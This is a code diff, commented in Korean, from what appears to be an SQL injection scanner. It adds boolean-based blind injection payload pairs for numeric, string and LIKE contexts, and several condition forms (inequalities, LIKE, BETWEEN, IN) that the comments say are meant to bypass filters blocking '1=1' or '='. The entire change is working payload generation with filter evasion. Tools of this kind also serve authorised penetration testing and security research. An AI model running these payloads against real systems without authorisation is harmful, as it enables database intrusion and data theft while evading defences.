@@ -29,12 +29,56 @@ class BooleanPair:
     false_payload: str
 
 
+# 참/거짓 조건의 여러 표현 — '1=1' 이나 '=' 자체를 막는 필터를 우회하기 위해
+# 등가이지만 다른 연산자/구문을 쓰는 형태를 함께 시도한다.
+#   숫자 컨텍스트: AND <조건>
+_NUMERIC_CONDS = [
+    ("1=1", "1=2"),                              # 고전
+    ("2>1", "2<1"),                              # '=' 없이 부등호
+    ("1<2", "1>2"),
+    ("1 LIKE 1", "1 LIKE 2"),                    # LIKE 로 비교
+    ("1 BETWEEN 1 AND 1", "1 BETWEEN 3 AND 4"),  # BETWEEN
+    ("1 IN (1)", "1 IN (2)"),                    # IN
+]
+#   문자열 컨텍스트: base' AND <조건>   (뒤 따옴표는 원본 쿼리가 닫음)
+_STRING_CONDS = [
+    ("'1'='1", "'1'='2"),
+    ("'1'<'2", "'1'>'2"),
+    ("'1' LIKE '1", "'1' LIKE '2"),
+]
+#   LIKE 컨텍스트: base%' AND <조건> --   (명시적으로 닫고 주석으로 뒤 제거)
+_LIKE_CONDS = [
+    ("'1'='1'", "'1'='2'"),
+    ("'1'<'2'", "'1'>'2'"),
+    ("'1' LIKE '1'", "'1' LIKE '2'"),
+]
+
+
 def boolean_pairs(base: str) -> list[BooleanPair]:
-    """기준값(base)을 받아 컨텍스트별 참/거짓 페이로드 쌍을 생성."""
+    """기준값(base)으로 컨텍스트별 참/거짓 페이로드 쌍을 생성.
+
+    각 컨텍스트마다 여러 조건 표현('=' 외에 부등호/LIKE/BETWEEN/IN)을 포함해,
+    '1=1' 같은 특정 패턴을 막는 필터도 우회를 시도한다.
+    """
+    pairs: list[BooleanPair] = []
+    for t, f in _NUMERIC_CONDS:
+        pairs.append(BooleanPair("numeric", f"{base} AND {t}", f"{base} AND {f}"))
+    for t, f in _STRING_CONDS:
+        pairs.append(BooleanPair("string", f"{base}' AND {t}", f"{base}' AND {f}"))
+    for t, f in _LIKE_CONDS:
+        pairs.append(BooleanPair("like", f"{base}%' AND {t} -- ", f"{base}%' AND {f} -- "))
+    return pairs
+
+
+def classic_boolean_pairs(base: str) -> list[BooleanPair]:
+    """컨텍스트별 고전형(=기반) 쌍 1개씩 — 표현 변형(obfuscation) 적용 대상."""
+    tn, fn = _NUMERIC_CONDS[0]
+    ts, fs = _STRING_CONDS[0]
+    tl, fl = _LIKE_CONDS[0]
     return [
-        BooleanPair("numeric", f"{base} AND 1=1", f"{base} AND 1=2"),
-        BooleanPair("string", f"{base}' AND '1'='1", f"{base}' AND '1'='2"),
-        BooleanPair("like", f"{base}%' AND '1'='1' -- ", f"{base}%' AND '1'='2' -- "),
+        BooleanPair("numeric", f"{base} AND {tn}", f"{base} AND {fn}"),
+        BooleanPair("string", f"{base}' AND {ts}", f"{base}' AND {fs}"),
+        BooleanPair("like", f"{base}%' AND {tl} -- ", f"{base}%' AND {fl} -- "),
     ]
 
 
